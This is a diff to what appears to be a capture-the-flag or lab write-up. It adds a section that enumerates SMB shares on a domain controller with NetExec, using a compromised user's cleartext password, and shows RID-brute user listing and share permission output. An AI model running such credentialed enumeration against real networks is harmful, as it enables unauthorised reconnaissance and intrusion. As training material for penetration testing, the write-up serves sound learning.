@@ -607,6 +607,8 @@ SMB         10.0.0.4        445    DC01             [+] gearvault.local\b.brown:
 
 This user is now compromised!
 
+# Domain enumeration as `b.brown`
+
 ```python
 ❯❯❯ nxc smb dc01.gearvault.local -u b.brown -p 'BrowN!!!2026' --rid-brute 20000 | grep SidTypeUser | cut -d '\' -f 2 | cut -d ' ' -f 1 | tee users.txt
 Administrator
@@ -625,6 +627,22 @@ svc-useradmin
 ```
 
 From here ill grab all the users
+
+```python
+❯❯❯ nxc smb dc01.gearvault.local -u b.brown -p 'BrowN!!!2026' --shares            
+SMB         10.0.0.4        445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:gearvault.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\b.brown:BrowN!!!2026 
+SMB         10.0.0.4        445    DC01             [*] Enumerated shares
+SMB         10.0.0.4        445    DC01             Share           Permissions     Type       Remark
+SMB         10.0.0.4        445    DC01             -----           -----------     ----       ------
+SMB         10.0.0.4        445    DC01             ADMIN$                          DISKTREE   Remote Admin
+SMB         10.0.0.4        445    DC01             C$                              DISKTREE   Default share
+SMB         10.0.0.4        445    DC01             IPC$            READ            IPC        Remote IPC
+SMB         10.0.0.4        445    DC01             NETLOGON        READ            DISKTREE   Logon server share 
+SMB         10.0.0.4        445    DC01             SYSVOL          READ            DISKTREE   Logon server share 
+```
+
+Just default read access on shares
 
 
 
